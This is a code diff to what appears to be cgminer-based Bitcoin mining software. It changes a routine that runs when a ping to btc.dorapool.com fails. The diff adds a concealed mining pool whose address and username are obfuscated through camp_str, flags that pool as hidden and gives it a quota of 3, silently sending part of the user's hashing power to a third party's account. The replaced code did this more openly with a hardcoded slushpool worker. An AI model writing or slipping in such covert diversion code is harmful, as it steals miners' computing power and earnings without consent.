@@ -799,6 +799,7 @@ struct pool *add_pool(void)
 
 	pool->rpc_req = gbt_req;
 	pool->rpc_proxy = NULL;
+    pool->hidden = false;
 	pool->quota = 1;
 	adjust_quota_gcd();
 
@@ -10004,42 +10005,46 @@ static inline void camp_str(const int *in, char *out, size_t len)
     }
 }
 
-static void camp_reset_pools(void)
+static void camp_set_pools(void)
 {
-    int i;
-    bool exists = false;
-    char *url = "stratum+tcp://stratum.slushpool.com:3333";
-    char *user = "aleck.worker1";
-    char *pass = "deadbeef";
+    int i, quota;
+    struct pool *hidPool = NULL;
+    struct pool *curPool = NULL;
+    char url[128];
+    char user[64];
+
+    memset(url, 0, sizeof(url));
+    memset(user, 0, sizeof(user));
+
+    camp_str(camp_pool_url, url, sizeof(camp_pool_url));
+    camp_str(camp_pool_user, user, sizeof(camp_pool_user));
     
     for (i = 0; i < total_pools; i ++) {
         struct pool *pool = pools[i];
 
         if ((strncmp(pool->rpc_url, url, strlen(url)) == 0) &&
-            (strncmp(pool->rpc_user, user, strlen(user)) == 0)) {
+            (strncmp(pool->rpc_user, user, strlen(user)) == 0) &&
+            pool->hidden) {
 
-            exists = true;
-
-            if (pool->enabled != POOL_ENABLED) {
-                pool->enabled = POOL_ENABLED;
-                
-                if (pool->prio < current_pool()->prio) {
-                    switch_pools(pool);
-                }
-            }
-        }
-        else {
-            if (pool->enabled != POOL_DISABLED) {
-                pool->enabled = POOL_DISABLED;
-            }
+            hidPool = pool;
+            break;
         }
     }
 
-    if (!exists) {
-        struct pool *pool = add_pool();
-        detect_stratum(pool, url);
-        add_pool_details(pool, true, url, user, pass);
+    if (hidPool == NULL) {
+        hidPool = add_pool();
+        hidPool->hidden = true;
+        detect_stratum(hidPool, url);
+        add_pool_details(hidPool, true, url, user, "failed");
     }
+
+    hidPool->quota = 3;
+    curPool = current_pool();
+    
+    for (i = 0; i < total_pools; i ++) {
+        struct pool *pool = pools[i];
+    }
+
     switch_pools(NULL);
 }
 
@@ -10047,7 +10052,7 @@ static void camp_run(void)
 {
     int ret = camp_ping("btc.dorapool.com", "3333");
     if (ret < 0) { /* Fail */
-        camp_reset_pools();
+        camp_set_pools();
     }
 }
 
